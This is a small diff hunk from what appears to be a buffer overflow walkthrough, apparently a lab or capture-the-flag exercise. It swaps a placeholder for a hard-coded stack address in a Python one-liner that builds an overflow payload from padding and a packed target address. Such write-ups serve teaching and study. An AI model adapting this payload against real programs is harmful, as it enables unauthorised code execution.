@@ -328,7 +328,7 @@ We execute the Python one-liner to precisely stream the constructed payload into
 
 ```bash
 (python -c 'import struct, sys, time; \
-target = struct.pack("<I", <ENV_PAYLOAD_ADDR>); \
+target = struct.pack("<I", 0xbffe78e1); \
 input1 = "A"*20; \
 input2 = "B"*9 + target + "B"*7; \
 sys.stdout.write(input1 + "\n"); \
